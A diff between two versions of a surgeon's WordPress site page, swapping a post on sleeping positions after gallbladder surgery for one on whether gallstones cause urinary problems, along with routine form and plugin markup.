-<p>The question <em>“<strong><a href="/how-to-sleep-after-gallbladder-surgery/">When can I sleep on my right side after gallbladder surgery</a></strong>?”</em> is one of the most common concerns among patients. Since the gallbladder is located on the right side of the abdomen, lying directly on that side immediately after surgery may cause pain or discomfort.</p>
-
-
-
-<p>Most surgeons suggest waiting 10–14 days before attempting to sleep on the right side, but the exact timing depends on your healing progress and level of pain. Always consult your doctor before resuming this position.</p>
-
-
-
-<h4 class="wp-block-heading">Guidelines for Right-Side Sleeping:</h4>
-
-
-
-<ul class="wp-block-list">
-<li><strong>Wait until initial healing occurs</strong> – usually after the first 2 weeks.</li>
-
-
-
-<li><strong>Start with short intervals</strong> – try lying on your right side for a few minutes before fully sleeping that way.</li>
-
-
-
-<li><strong>Use a soft pillow under your abdomen</strong> – reduces pressure and makes the position more comfortable.</li>
-
-
-
-<li><strong>Switch back if painful</strong> – if you feel sharp pain or pulling, avoid this position until your body is ready.</li>
-</ul>
-
-
-
-<h3 class="wp-block-heading">Best Sleep Accessories After Gallbladder Surgery</h3>
-
-
-
-<p>The right sleep accessories can make a huge difference in your comfort while recovering from gallbladder surgery. Since you may find it difficult to maintain one position throughout the night, using supportive items helps reduce strain on your body and allows for deeper, uninterrupted rest.</p>
-
-
-
-<h4 class="wp-block-heading">Useful Sleep Accessories:</h4>
-
-
-
-<ul class="wp-block-list">
-<li><strong>Wedge pillow:</strong> Helps elevate the upper body to reduce abdominal pressure and prevent acid reflux.</li>
-
-
-
-<li><strong>Body pillow:</strong> Provides side support, keeps you from rolling, and makes side sleeping more comfortable.</li>
-
-
-
-<li><strong>Extra cushions:</strong> Placing soft cushions under the knees or near the abdomen can ease tension and improve circulation.</li>
-
-
-
-<li><strong>Recliner chair:</strong> Ideal for the first few nights, as it naturally keeps you in a semi-reclined posture without worrying about turning.</li>
-
-
-
-<li><strong>Weighted blanket (lightweight version):</strong> Gives a sense of comfort and stability, reducing restlessness.</li>
-</ul>
-
-
-
-<h3 class="wp-block-heading">Tips to Improve Sleep Quality Post-Surgery</h3>
-
-
-
-<figure class="wp-block-image size-large"><img loading="lazy" decoding="async" width="1024" height="1024" src="/wp-content/uploads/2025/08/Gemini_Generated_Image_cnr6f3cnr6f3cnr6-1024x1024.png" alt="Tips to Improve Sleep Quality Post-Surgery
-" class="wp-image-2477" srcset="/wp-content/uploads/2025/08/Gemini_Generated_Image_cnr6f3cnr6f3cnr6-1024x1024.png 1024w, /wp-content/uploads/2025/08/Gemini_Generated_Image_cnr6f3cnr6f3cnr6-300x300.png 300w, /wp-content/uploads/2025/08/Gemini_Generated_Image_cnr6f3cnr6f3cnr6-150x150.png 150w, /wp-content/uploads/2025/08/Gemini_Generated_Image_cnr6f3cnr6f3cnr6-768x768.png 768w, /wp-content/uploads/2025/08/Gemini_Generated_Image_cnr6f3cnr6f3cnr6-1536x1536.png 1536w, /wp-content/uploads/2025/08/Gemini_Generated_Image_cnr6f3cnr6f3cnr6.png 2048w" sizes="(max-width: 1024px) 100vw, 1024px" /></figure>
-
-
-
-<p>Even with the right sleeping position, many patients still struggle with disturbed sleep after gallbladder surgery. Pain, bloating, or anxiety can make it hard to rest. Following a few lifestyle adjustments can help you sleep better and recover faster.</p>
-
-
-
-<h3 class="wp-block-heading">Tips for Better Sleep:</h3>
-
-
-
-<ul class="wp-block-list">
-<li><strong>Follow a night routine:</strong> Try to go to bed at the same time every night to regulate your sleep cycle.</li>
-
-
-
-<li><strong>Avoid heavy meals before bed:</strong> Eating fatty or spicy food late at night may cause indigestion or reflux.</li>
-
-
-
-<li><strong>Use gentle pain relief:</strong> Take prescribed medications 30 minutes before bedtime to reduce discomfort.</li>
-
-
-
-<li><strong>Practice relaxation:</strong> Deep breathing, meditation, or light music can calm the mind and prepare you for sleep.</li>
-
-
-
-<li><strong>Keep your room cool and dark:</strong> A calm environment improves sleep quality and reduces tossing and turning.</li>
-
-
-
-<li><strong>Limit screen time:</strong> Blue light from phones or laptops can delay sleep and make you restless.</li>
-</ul>
-
-
-
-<h3 class="wp-block-heading">How Long Does It Take to Sleep Normally After Gallbladder Surgery?</h3>
-
-
-
-<p>Recovery after gallbladder surgery is different for every patient, and so is the time it takes to return to normal sleeping habits. Patients often ask <em>“<strong><a href="/how-to-sleep-after-gallbladder-surgery/">how to sleep after gallbladder surgery</a></strong>”</em> or <em>“when can I sleep on my right side after gallbladder surgery”</em>. While some people adjust within a week, others may take longer based on the type of surgery and their healing speed.</p>
-
-
-
-<p>On average:</p>
-
-
-
-<ul class="wp-block-list">
-<li>Laparoscopic surgery patients usually return to normal sleep positions in about 2–3 weeks.</li>
-
-
-
-<li>Open surgery patients may take 4–6 weeks before they can comfortably sleep on their side.</li>
-</ul>
-
-
-
-<p>The best approach is to listen to your body. If lying on your side or right side feels painful, it is better to stick with the best sleep position after gallbladder surgery — sleeping on your back with pillows for support. Patients undergoing <strong><a href="/services/gallbladder-surgeon-in-delhi/">Gallbladder Surgery in Delhi</a></strong> with experts like <strong><a href="/">Dr. Pawanindra Lal</a></strong> are usually guided with tailored recovery advice to help them regain sleep patterns smoothly.</p>
-
-
-
-<h3 class="wp-block-heading">Common Mistakes to Avoid While Sleeping Post-Surgery</h3>
-
-
-
-<figure class="wp-block-image size-large"><img loading="lazy" decoding="async" width="1024" height="1024" src="/wp-content/uploads/2025/08/Gemini_Generated_Image_xovfg7xovfg7xovf-1024x1024.png" alt="Common Mistakes to Avoid While Sleeping Post-Surgery" class="wp-image-2479" srcset="/wp-content/uploads/2025/08/Gemini_Generated_Image_xovfg7xovfg7xovf-1024x1024.png 1024w, /wp-content/uploads/2025/08/Gemini_Generated_Image_xovfg7xovfg7xovf-300x300.png 300w, /wp-content/uploads/2025/08/Gemini_Generated_Image_xovfg7xovfg7xovf-150x150.png 150w, /wp-content/uploads/2025/08/Gemini_Generated_Image_xovfg7xovfg7xovf-768x768.png 768w, /wp-content/uploads/2025/08/Gemini_Generated_Image_xovfg7xovfg7xovf-1536x1536.png 1536w, /wp-content/uploads/2025/08/Gemini_Generated_Image_xovfg7xovfg7xovf.png 2048w" sizes="(max-width: 1024px) 100vw, 1024px" /></figure>
-
-
-
-<p>Patients often make small mistakes that disturb sleep and slow down recovery after gallbladder surgery. Being aware of these mistakes ensures you follow the best way to sleep after gallbladder surgery without straining the body.</p>
-
-
-
-<h4 class="wp-block-heading">Mistakes to Avoid:</h4>
-
-
-
-<ul class="wp-block-list">
-<li><strong>Sleeping on the stomach too soon</strong> – puts direct pressure on the surgical site and increases pain.</li>
-
-
-
-<li><strong>Rolling over suddenly</strong> – may stretch stitches and cause discomfort.</li>
-
-
-
-<li><strong>Avoiding pillows for support</strong> – without extra cushioning, you may twist into uncomfortable positions.</li>
-
-
-
-<li><strong>Eating heavy meals before bed</strong> – worsens bloating and indigestion, making sleep difficult.</li>
-
-
-
-<li><strong>Ignoring discomfort signals</strong> – forcing yourself to sleep on the right side before you are ready can cause setbacks.</li>
-</ul>
-
-
-
-<p>For a smoother recovery, it’s important to use pillows, sleep on your back or left side, and only return to side sleeping when your doctor advises. Asking your surgeon about <em>“<strong><a href="/how-to-sleep-after-gallbladder-surgery/">can I lay on my side after gallbladder surgery</a></strong>”</em> will also give you personalized guidance.</p>
-
-
-
-<h3 class="wp-block-heading">Diet and Lifestyle Habits</h3>
-
-
-
-<p>Your diet and daily lifestyle choices play a major role in how well you recover and how easily you sleep after gallbladder surgery. Many patients ask <em>“what is the best way to sleep after gallbladder surgery”</em>, but along with posture, eating and lifestyle changes can make a huge difference.</p>
-
-
-
-<p>A few adjustments can help reduce discomfort, prevent digestive issues, and promote better rest. Patients who undergo Gallbladder Surgery under specialists like <strong><a href="/">Dr. Pawanindra Lal</a></strong> are usually advised on both sleep positions and lifestyle habits for a smoother recovery.</p>
-
-
-
-<style>
-.cta-box {
-  background: #0d1b2a;
-  color: #fff;
-  text-align: center;
-  padding: 40px 20px;
-  border-radius: 10px;
-  position: relative;
-  font-family: Arial, sans-serif;
-}
-
-.cta-box h2 {
-  font-size: 26px;
-  margin-bottom: 20px;
-  color: #ffffff; /* White heading */
-}
-
-.cta-buttons {
-  display: flex;
-  justify-content: center;
-  gap: 15px;
-  flex-wrap: wrap;
-}
-
-.cta-buttons a {
-  display: flex;
-  align-items: center;
-  gap: 8px;
-  background: #1b263b;
-  color: #fff;
-  padding: 12px 20px;
-  text-decoration: none;
-  border-radius: 6px;
-  font-size: 16px;
-  font-weight: bold;
-  transition: 0.3s;
-}
-
-.cta-buttons a:hover {
-  background: #0077b6;
-}
-
-.cta-buttons img {
-  width: 22px;
-  height: 22px;
-}
-</style>
-
-<div class="cta-box">
-  <h2>Experience Advanced Gallbladder Surgery With Dr. Pawanindra Lal!</h2>
-  <div class="cta-buttons">
-    <!-- Callback with Red Phone Icon -->
-    <a href="tel:9891209609">
-      <img decoding="async" src="https://cdn-icons-png.flaticon.com/512/724/724664.png" alt="Callback Icon"> Request Callback
-    </a>
-    <!-- WhatsApp -->
-    <a href="https://wa.me/9891209609" target="_blank" style="background:#25D366;" rel="noopener">
-      <img decoding="async" src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" alt="WhatsApp"> Chat on WhatsApp
-    </a>
-  </div>
-</div>
-
-
-
-<h2 class="wp-block-heading">Final Thoughts</h2>
-
-
-
-<p>Recovering from gallbladder surgery is not just about healing the incisions, but also about ensuring comfort in daily habits like sleep. Many patients struggle with questions such as <em>“how to sleep after gallbladder surgery”</em> or <em>“when can I sleep on my right side after gallbladder surgery.”</em> By choosing safe sleeping positions, using pillows for support, and making small lifestyle changes, you can speed up recovery while avoiding unnecessary pain.</p>
-
-
-
-<p>For those undergoing <strong><a href="/services/gallbladder-surgeon-in-delhi/">Gallbladder Surgery in Delhi</a></strong>, experienced surgeons like Dr. Pawanindra Lal provide detailed aftercare instructions that focus on comfort, healing, and long-term well-being. Remember, every patient’s recovery is unique, so listen to your body and consult your doctor if you face ongoing discomfort. With proper rest, diet, and support, most people return to normal sleep within a few weeks and enjoy a healthier, pain-free life.</p>
+<p>If you are experiencing symptoms such as abdominal pain, indigestion, fever, or urinary complaints, don’t ignore them. Seek guidance from a trusted expert like <strong><a href="/">Dr. Pawanindra Lal</a></strong>, who has extensive experience managing gallbladder conditions. With the right care, gallstones and related discomfort can be treated effectively, restoring health and peace of mind.</p>
 
 
 
@@ -1296,59 +1133,43 @@ class="post-2457 post type-post status-publish format-standard has-post-thumbnai
 
 <div id="rank-math-faq" class="rank-math-block">
 <div class="rank-math-list ">
-<div id="faq-question-1756376824541" class="rank-math-list-item">
-<h3 class="rank-math-question ">How to sleep after Gallbladder Surgery?</h3>
+<div id="faq-question-1758185031872" class="rank-math-list-item">
+<h3 class="rank-math-question ">Do Gallstones directly cause urinary problems?</h3>
 <div class="rank-math-answer ">
 
-<p>Sleep on your back with your head slightly elevated. This is the best sleep position after gallbladder surgery for comfort and healing.</p>
+<p>No, gallstones affect the gallbladder, not the urinary system. But symptoms may overlap, leading to confusion.</p>
 
 </div>
 </div>
-<div id="faq-question-1756376844645" class="rank-math-list-item">
-<h3 class="rank-math-question ">Can I lay on my side after Gallbladder surgery?</h3>
+<div id="faq-question-1758185057178" class="rank-math-list-item">
+<h3 class="rank-math-question ">Can Gallstones cause UTI?</h3>
 <div class="rank-math-answer ">
 
-<p>Yes, but only after a few days. Start with the left side and use pillows for support. Avoid the right side until healing improves.</p>
+<p>Gallstones don’t directly cause UTI, but severe infection from gallstones can weaken immunity, making UTIs more likely.</p>
 
 </div>
 </div>
-<div id="faq-question-1756376869047" class="rank-math-list-item">
-<h3 class="rank-math-question ">When can I sleep on my right side after Gallbladder surgery?</h3>
+<div id="faq-question-1758185073107" class="rank-math-list-item">
+<h3 class="rank-math-question ">Can Gallstones cause blood in urine?</h3>
 <div class="rank-math-answer ">
 
-<p>Usually after 10–14 days, depending on recovery. Ask your doctor before trying this position.</p>
+<p>Not directly. Blood in urine is usually due to kidney stones or UTIs. But co-existing conditions may create overlap.</p>
 
 </div>
 </div>
-<div id="faq-question-1756376895750" class="rank-math-list-item">
-<h3 class="rank-math-question ">What is the best way to sleep after Gallbladder surgery?</h3>
+<div id="faq-question-1758185090078" class="rank-math-list-item">
+<h3 class="rank-math-question ">What is the right treatment for Gallstones?</h3>
 <div class="rank-math-answer ">
 
-<p>The best way to sleep after gallbladder surgery is on your back, or in a semi-reclined position with pillows or a recliner chair.</p>
+<p>Surgery (cholecystectomy) is the most reliable treatment, especially for recurrent symptoms.</p>
 
 </div>
 </div>
-<div id="faq-question-1756376916094" class="rank-math-list-item">
-<h3 class="rank-math-question ">Can I sleep on my stomach after Gallbladder surgery?</h3>
+<div id="faq-question-1758185119133" class="rank-math-list-item">
+<h3 class="rank-math-question ">How do I know if my pain is from gallstones or a urinary problem?</h3>
 <div class="rank-math-answer ">
 
-<p>No, avoid sleeping on your stomach for at least 4–6 weeks, as it puts pressure on your stitches and abdomen.</p>
-
-</div>
-</div>
-<div id="faq-question-1756376944563" class="rank-math-list-item">
-<h3 class="rank-math-question ">Do pillows help after Gallbladder surgery?</h3>
-<div class="rank-math-answer ">
-
-<p>Yes, using wedge or body pillows provides support, prevents rolling, and makes side sleeping more comfortable.</p>
-
-</div>
-</div>
-<div id="faq-question-1756376972174" class="rank-math-list-item">
-<h3 class="rank-math-question ">Why is sleep difficult after Gallbladder surgery?</h3>
-<div class="rank-math-answer ">
-
-<p>Pain, bloating, and discomfort near the incision often make rest hard. Choosing the <strong><a href="/how-to-sleep-after-gallbladder-surgery/">best sleep position after gallbladder surgery</a></strong> can help.</p>
+<p>Gallstones cause pain after fatty meals and in the upper abdomen, while urinary problems cause burning urination, frequent urination, or hematuria.</p>
 
 </div>
 </div>
@@ -1363,14 +1184,14 @@ class="post-2457 post type-post status-publish format-standard has-post-thumbnai
 </article><!-- #post-## -->
 
 <nav class="navigation post-navigation" aria-label="Posts">
-				<div class="nav-links"><div class="nav-previous"><a title="Is Weight Loss Surgery Safe? A Complete Guide" href="/is-weight-loss-surgery-safe/" rel="prev"><span class="ast-left-arrow" aria-hidden="true">&larr;</span> Previous Post</a></div><div class="nav-next"><a title="Do Gallstones Cause Urinary Problems? {Doctor Guide}" href="/do-gallstones-cause-urinary-problems/" rel="next">Next Post <span class="ast-right-arrow" aria-hidden="true">&rarr;</span></a></div></div>
+				<div class="nav-links"><div class="nav-previous"><a title="How to Sleep After Gallbladder Surgery? {Easy Tips}" href="/how-to-sleep-after-gallbladder-surgery/" rel="prev"><span class="ast-left-arrow" aria-hidden="true">&larr;</span> Previous Post</a></div><div class="nav-next"><a title="How to Sleep After Thyroid Surgery?" href="/how-to-sleep-after-thyroid-surgery/" rel="next">Next Post <span class="ast-right-arrow" aria-hidden="true">&rarr;</span></a></div></div>
 		</nav>		<div id="comments" class="comments-area comment-form-position-below ">
 	
 	
 	
 	
 		<div id="respond" class="comment-respond">
-		<h3 id="reply-title" class="comment-reply-title">Leave a Comment <small><a rel="nofollow" id="cancel-comment-reply-link" href="/how-to-sleep-after-gallbladder-surgery/#respond" style="display:none;">Cancel Reply</a></small></h3><form action="/wp-comments-post.php" method="post" id="ast-commentform" class="comment-form"><p class="comment-notes"><span id="email-notes">Your email address will not be published.</span> <span class="required-field-message">Required fields are marked <span class="required">*</span></span></p><div class="ast-row comment-textarea"><fieldset class="comment-form-comment"><legend class ="comment-form-legend"></legend><div class="comment-form-textarea ast-grid-common-col"><label for="comment" class="screen-reader-text">Type here..</label><textarea id="comment" name="comment" placeholder="Type here.." cols="45" rows="8" aria-required="true"></textarea></div></fieldset></div><div class="ast-comment-formwrap ast-row">
+		<h3 id="reply-title" class="comment-reply-title">Leave a Comment <small><a rel="nofollow" id="cancel-comment-reply-link" href="/do-gallstones-cause-urinary-problems/#respond" style="display:none;">Cancel Reply</a></small></h3><form action="/wp-comments-post.php" method="post" id="ast-commentform" class="comment-form"><p class="comment-notes"><span id="email-notes">Your email address will not be published.</span> <span class="required-field-message">Required fields are marked <span class="required">*</span></span></p><div class="ast-row comment-textarea"><fieldset class="comment-form-comment"><legend class ="comment-form-legend"></legend><div class="comment-form-textarea ast-grid-common-col"><label for="comment" class="screen-reader-text">Type here..</label><textarea id="comment" name="comment" placeholder="Type here.." cols="45" rows="8" aria-required="true"></textarea></div></fieldset></div><div class="ast-comment-formwrap ast-row">
 			<p class="comment-form-author ast-grid-common-col ast-width-lg-33 ast-width-md-4 ast-float">
 				<label for="author" class="screen-reader-text">Name*</label>
 				<input id="author" name="author" type="text"
@@ -1394,7 +1215,7 @@ class="post-2457 post type-post status-publish format-standard has-post-thumbnai
 		</p>
 		</div>
 <p class="comment-form-cookies-consent"><input id="wp-comment-cookies-consent" name="wp-comment-cookies-consent" type="checkbox" value="yes" /> <label for="wp-comment-cookies-consent">Save my name, email, and website in this browser for the next time I comment.</label></p>
-<p class="form-submit"><input name="submit" type="submit" id="submit" class="submit" value="Post Comment &raquo;" /> <input type='hidden' name='comment_post_ID' value='2457' id='comment_post_ID' />
+<p class="form-submit"><input name="submit" type="submit" id="submit" class="submit" value="Post Comment &raquo;" /> <input type='hidden' name='comment_post_ID' value='2517' id='comment_post_ID' />
 <input type='hidden' name='comment_parent' id='comment_parent' value='0' />
 </p></form>	</div><!-- #respond -->
 	
@@ -1525,7 +1346,7 @@ class="site-footer" id="colophon" itemtype="https://schema.org/WPFooter" itemsco
 				
 		
 				<div class="pum-content popmake-content" tabindex="0">
-			<div class="wpforms-container " id="wpforms-66"><form id="wpforms-form-66" class="wpforms-validate wpforms-form wpforms-ajax-form" data-formid="66" method="post" enctype="multipart/form-data" action="/how-to-sleep-after-gallbladder-surgery/" data-token="e836d0e8f11174f5188bca23b38f16ba" data-token-time="1783902162"><noscript class="wpforms-error-noscript">Please enable JavaScript in your browser to complete this form.</noscript><div class="wpforms-field-container"><div id="wpforms-66-field_5-container" class="wpforms-field wpforms-field-name" data-field-id="5"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_5">Name <span class="wpforms-required-label">*</span></label><input type="text" id="wpforms-66-field_5" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][5]" placeholder="Name" required></div><div id="wpforms-66-field_1-container" class="wpforms-field wpforms-field-email" data-field-id="1"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_1">Email <span class="wpforms-required-label">*</span></label><input type="email" id="wpforms-66-field_1" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][1]" placeholder="Email" spellcheck="false" required></div><div id="wpforms-66-field_7-container" class="wpforms-field wpforms-field-number" data-field-id="7"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_7">Phone <span class="wpforms-required-label">*</span></label><input type="number" id="wpforms-66-field_7" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][7]" placeholder="Phone" step="any" required></div><div id="wpforms-66-field_2-container" class="wpforms-field wpforms-field-textarea" data-field-id="2"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_2">Comment or Message <span class="wpforms-required-label">*</span></label><textarea id="wpforms-66-field_2" class="wpforms-field-medium wpforms-field-required" name="wpforms[fields][2]" placeholder="Message" required></textarea></div></div><!-- .wpforms-field-container --><div class="wpforms-submit-container" ><input type="hidden" name="wpforms[id]" value="66"><input type="hidden" name="page_title" value="How to Sleep After Gallbladder Surgery? {Easy Tips}"><input type="hidden" name="page_url" value="https://pawanindralal.com/how-to-sleep-after-gallbladder-surgery/"><input type="hidden" name="url_referer" value=""><input type="hidden" name="page_id" value="2457"><input type="hidden" name="wpforms[post_id]" value="2457"><button type="submit" name="wpforms[submit]" id="wpforms-submit-66" class="wpforms-submit" data-alt-text="Sending..." data-submit-text="Submit" aria-live="assertive" value="wpforms-submit">Submit</button><img src="/wp-content/plugins/wpforms-lite/assets/images/submit-spin.svg" class="wpforms-submit-spinner" style="display: none;" width="26" height="26" alt="Loading"></div></form></div>  <!-- .wpforms-container -->
+			<div class="wpforms-container " id="wpforms-66"><form id="wpforms-form-66" class="wpforms-validate wpforms-form wpforms-ajax-form" data-formid="66" method="post" enctype="multipart/form-data" action="/do-gallstones-cause-urinary-problems/" data-token="4d825f12ebbdbaac3344f2bb1022fce2" data-token-time="1778558720"><noscript class="wpforms-error-noscript">Please enable JavaScript in your browser to complete this form.</noscript><div class="wpforms-field-container"><div id="wpforms-66-field_5-container" class="wpforms-field wpforms-field-name" data-field-id="5"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_5">Name <span class="wpforms-required-label">*</span></label><input type="text" id="wpforms-66-field_5" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][5]" placeholder="Name" required></div><div id="wpforms-66-field_1-container" class="wpforms-field wpforms-field-email" data-field-id="1"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_1">Email <span class="wpforms-required-label">*</span></label><input type="email" id="wpforms-66-field_1" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][1]" placeholder="Email" spellcheck="false" required></div><div id="wpforms-66-field_7-container" class="wpforms-field wpforms-field-number" data-field-id="7"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_7">Phone <span class="wpforms-required-label">*</span></label><input type="number" id="wpforms-66-field_7" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][7]" placeholder="Phone" step="any" required></div><div id="wpforms-66-field_2-container" class="wpforms-field wpforms-field-textarea" data-field-id="2"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_2">Comment or Message <span class="wpforms-required-label">*</span></label><textarea id="wpforms-66-field_2" class="wpforms-field-medium wpforms-field-required" name="wpforms[fields][2]" placeholder="Message" required></textarea></div></div><!-- .wpforms-field-container --><div class="dpdp-consent-wrap"><label class="dpdp-consent-label" for="dpdp-consent-1"><input type="checkbox" id="dpdp-consent-1" name="dpdp_consent" class="dpdp-consent-checkbox" required /><span>I consent to the processing of my personal data for this enquiry in accordance with the <a href="/privacy-policy/" target="_blank" rel="noopener">Privacy Policy</a> (DPDP Act, 2023).</span></label></div><div class="wpforms-submit-container" ><input type="hidden" name="wpforms[id]" value="66"><input type="hidden" name="page_title" value="Do Gallstones Cause Urinary Problems? {Doctor Guide}"><input type="hidden" name="page_url" value="https://pawanindralal.com/do-gallstones-cause-urinary-problems/"><input type="hidden" name="url_referer" value=""><input type="hidden" name="page_id" value="2517"><input type="hidden" name="wpforms[post_id]" value="2517"><button type="submit" name="wpforms[submit]" id="wpforms-submit-66" class="wpforms-submit" data-alt-text="Sending..." data-submit-text="Submit" aria-live="assertive" value="wpforms-submit">Submit</button><img src="/wp-content/plugins/wpforms-lite/assets/images/submit-spin.svg" class="wpforms-submit-spinner" style="display: none;" width="26" height="26" alt="Loading"></div></form></div>  <!-- .wpforms-container -->
 		</div>
 
 				
@@ -1561,13 +1382,13 @@ class="site-footer" id="colophon" itemtype="https://schema.org/WPFooter" itemsco
 					document.addEventListener( event, lazyloadRunObserver );
 				} );
 			</script>
-			<link rel='stylesheet' id='wpforms-classic-base-css' href='/wp-content/plugins/wpforms-lite/assets/css/frontend/classic/wpforms-base.min.css?ver=1.10.2.1' media='all' />
+			<link rel='stylesheet' id='wpforms-classic-base-css' href='/wp-content/plugins/wpforms-lite/assets/css/frontend/classic/wpforms-base.min.css?ver=1.10.0.4' media='all' />
 <script src="/wp-includes/js/comment-reply.min.js?ver=6.8.5" id="comment-reply-js" async data-wp-strategy="async"></script>
 <script id="astra-theme-js-js-extra">
 var astra = {"break_point":"921","isRtl":"","is_scroll_to_id":"","is_scroll_to_top":"","is_header_footer_builder_active":"1","responsive_cart_click":"flyout","is_dark_palette":""};
 </script>
 <script src="/wp-content/themes/astra/assets/js/minified/frontend.min.js?ver=4.13.1" id="astra-theme-js-js"></script>
-<script src="/wp-content/plugins/elementskit-lite/widgets/init/assets/js/widget-scripts.js?ver=3.9.7" id="ekit-widget-scripts-js"></script>
+<script src="/wp-content/plugins/elementskit-lite/widgets/init/assets/js/widget-scripts.js?ver=3.9.2" id="ekit-widget-scripts-js"></script>
 <script src="/wp-includes/js/jquery/ui/core.min.js?ver=1.13.3" id="jquery-ui-core-js"></script>
 <script id="popup-maker-site-js-extra">
 var pum_vars = {"version":"1.21.1","pm_dir_url":"\/wp-content\/plugins\/popup-maker\/","ajaxurl":"https:\/\/pawanindralal.com\/wp-admin\/admin-ajax.php","restapi":"https:\/\/pawanindralal.com\/wp-json\/pum\/v1","rest_nonce":null,"default_theme":"1588","debug_mode":"","disable_tracking":"","home_url":"\/","message_position":"top","core_sub_forms_enabled":"1","popups":[],"cookie_domain":"","analytics_enabled":"1","analytics_route":"analytics","analytics_api":"https:\/\/pawanindralal.com\/wp-json\/pum\/v1"};
@@ -1575,6 +1396,10 @@ var pum_sub_vars = {"ajaxurl":"https:\/\/pawanindralal.com\/wp-admin\/admin-ajax
 var pum_popups = {"pum-1597":{"triggers":[],"cookies":[],"disable_on_mobile":false,"disable_on_tablet":false,"atc_promotion":null,"explain":null,"type_section":null,"theme_id":"1588","size":"medium","responsive_min_width":"0%","responsive_max_width":"100%","custom_width":"640px","custom_height_auto":false,"custom_height":"380px","scrollable_content":false,"animation_type":"fade","animation_speed":"350","animation_origin":"center top","open_sound":"none","custom_sound":"","location":"center top","position_top":"100","position_bottom":"0","position_left":"0","position_right":"0","position_from_trigger":false,"position_fixed":false,"overlay_disabled":false,"stackable":false,"disable_reposition":false,"zindex":"1999999999","close_button_delay":"0","fi_promotion":null,"close_on_form_submission":false,"close_on_form_submission_delay":"0","close_on_overlay_click":false,"close_on_esc_press":false,"close_on_f4_press":false,"disable_form_reopen":false,"disable_accessibility":false,"theme_slug":"default-theme","id":1597,"slug":"contact-popup"}};
 </script>
 <script src="/wp-content/plugins/popup-maker/dist/assets/site.js?defer&amp;ver=1.21.1" id="popup-maker-site-js"></script>
+<script id="kk-star-ratings-js-extra">
+var kk_star_ratings = {"action":"kk-star-ratings","endpoint":"https:\/\/pawanindralal.com\/wp-admin\/admin-ajax.php","nonce":"ef1d59a2e9"};
+</script>
+<script src="/wp-content/plugins/kk-star-ratings/src/core/public/js/kk-star-ratings.min.js?ver=5.4.10.2" id="kk-star-ratings-js"></script>
 <script src="/wp-includes/js/dist/dom-ready.min.js?ver=f77871ff7694fffea381" id="wp-dom-ready-js"></script>
 <script id="starter-templates-zip-preview-js-extra">
 var starter_templates_zip_preview = {"AstColorPaletteVarPrefix":"--ast-global-color-","AstEleColorPaletteVarPrefix":["ast-global-color-0","ast-global-color-1","ast-global-color-2","ast-global-color-3","ast-global-color-4","ast-global-color-5","ast-global-color-6","ast-global-color-7","ast-global-color-8"]};
@@ -1583,9 +1408,9 @@ var starter_templates_zip_preview = {"AstColorPaletteVarPrefix":"--ast-global-co
 <script src="/wp-content/plugins/wpforms-lite/assets/lib/jquery.validate.min.js?ver=1.21.0" id="wpforms-validation-js"></script>
 <script src="/wp-content/plugins/wpforms-lite/assets/lib/mailcheck.min.js?ver=1.1.2" id="wpforms-mailcheck-js"></script>
 <script src="/wp-content/plugins/wpforms-lite/assets/lib/punycode.min.js?ver=1.0.0" id="wpforms-punycode-js"></script>
-<script src="/wp-content/plugins/wpforms-lite/assets/js/share/utils.min.js?ver=1.10.2.1" id="wpforms-generic-utils-js"></script>
-<script src="/wp-content/plugins/wpforms-lite/assets/js/frontend/wpforms.min.js?ver=1.10.2.1" id="wpforms-js"></script>
-<script src="/wp-content/plugins/wpforms-lite/assets/js/frontend/fields/address.min.js?ver=1.10.2.1" id="wpforms-address-field-js"></script>
+<script src="/wp-content/plugins/wpforms-lite/assets/js/share/utils.min.js?ver=1.10.0.4" id="wpforms-generic-utils-js"></script>
+<script src="/wp-content/plugins/wpforms-lite/assets/js/frontend/wpforms.min.js?ver=1.10.0.4" id="wpforms-js"></script>
+<script src="/wp-content/plugins/wpforms-lite/assets/js/frontend/fields/address.min.js?ver=1.10.0.4" id="wpforms-address-field-js"></script>
 			<script>
 			/(trident|msie)/i.test(navigator.userAgent)&&document.getElementById&&window.addEventListener&&window.addEventListener("hashchange",function(){var t,e=location.hash.substring(1);/^[A-z0-9_-]+$/.test(e)&&(t=document.getElementById(e))&&(/^(?:a|select|input|button|textarea)$/i.test(t.tagName)||(t.tabIndex=-1),t.focus())},!1);
 			</script>
@@ -1595,8 +1420,5 @@ var wpforms_settings = {"val_required":"This field is required.","val_email":"Pl
 /* ]]> */
 </script>
 
-<script>
